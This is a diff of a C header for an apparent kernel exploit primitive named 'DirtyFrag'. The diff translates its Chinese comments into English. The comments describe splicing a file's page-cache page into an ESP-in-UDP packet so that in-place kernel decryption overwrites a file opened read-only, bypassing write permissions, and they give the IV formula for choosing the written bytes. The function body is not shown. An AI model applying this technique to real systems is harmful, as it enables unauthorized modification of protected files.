@@ -1,16 +1,17 @@
 /*
- * 把一个文件的页缓存页挂进 UDP skb 并发出去 —— DirtyFrag 的核心动作。
+ * Attach a file's page-cache page to a UDP skb and send it—the core DirtyFrag operation.
  *
- * 报文布局（RFC 4303 + RFC 3948 ESP-in-UDP）：
- *     [ SPI(4) | Seq(4) | IV(16) | 密文(16) | ICV(icv_len) ]
- *                                   ^^^^^^^^ 这一段是**文件页缓存本身**，
- * 由 splice(2) 直接从文件挂进 pipe，不经过任何用户态缓冲 —— 这样 skb 的
- * frag 才指向页缓存页，内核就地解密的结果才会写回文件。
- * 若换成 memcpy/sendmsg，内核只会操作载荷副本，页缓存一个字节都不会变
- * （这正是 S9280 上这条链被证伪的原因，见 FEASIBILITY_VERDICT.md）。
+ * Packet layout (RFC 4303 + RFC 3948 ESP-in-UDP):
+ *     [ SPI(4) | Seq(4) | IV(16) | ciphertext(16) | ICV(icv_len) ]
+ *                                   ^^^^^^^^ This segment is the **file page cache itself**,
+ * attached directly from the file to the pipe with splice(2), without any userspace buffer.
+ * This makes the skb's frag point to the page-cache page, so in-place kernel decryption
+ * writes the result back to the file.
+ * With memcpy/sendmsg, the kernel would operate only on a payload copy, leaving every
+ * page-cache byte unchanged (which is why this chain was disproved on S9280; see FEASIBILITY_VERDICT.md).
  *
- * IV 由调用方按 `IV = AES_DEC(key, C_old) XOR C_new` 反推，使解密结果正好
- * 等于期望写入的内容。
+ * The caller derives IV as `IV = AES_DEC(key, C_old) XOR C_new`, so the decrypted result
+ * exactly matches the content to be written.
  */
 #ifndef DFR_SPLICE_H
 #define DFR_SPLICE_H
@@ -20,19 +21,19 @@
 #include <sys/types.h>
 
 /**
- * 用一页 16 字节的块改写目标文件的页缓存。
+ * Rewrite the target file's page cache using one 16-byte block.
  *
- * @param udp_fd    已 connect 到 encap 端口的 UDP socket
- * @param file_fd   目标文件 fd（只读打开即可，原语绕过写权限）
- * @param offset    文件内偏移（须 16 字节对齐）
- * @param spi       与已安装 SA 一致的 SPI
- * @param seq       ESP 序列号
- * @param aes_key   AES-256 密钥（32 字节，与 SA 的 cbc(aes) 一致）
- * @param auth_key  HMAC 密钥（与 SA 的 hmac(sha256) 一致）
- * @param auth_key_len 认证密钥长度（字节）
- * @param icv_len   随包附加的 ICV 字节数（必须等于 SA 的 authsize）
- * @param desired   期望写入的 16 字节内容
- * @return 0 成功；负值为 -errno（或 -EIO 表示 splice 长度不符）
+ * @param udp_fd    UDP socket connected to the encapsulation port
+ * @param file_fd   Target file fd (read-only is sufficient; the primitive bypasses write permissions)
+ * @param offset    File offset (must be 16-byte aligned)
+ * @param spi       SPI matching the installed SA
+ * @param seq       ESP sequence number
+ * @param aes_key   AES-256 key (32 bytes, matching the SA's cbc(aes))
+ * @param auth_key  HMAC key (matching the SA's hmac(sha256))
+ * @param auth_key_len Authentication key length (bytes)
+ * @param icv_len   Number of ICV bytes appended to the packet (must equal the SA's authsize)
+ * @param desired   Desired 16-byte content to write
+ * @return 0 on success; negative -errno (or -EIO if the splice length is incorrect)
  */
 int dfr_write_block16(int udp_fd, int file_fd, off_t offset,
                       uint32_t spi, uint32_t seq,
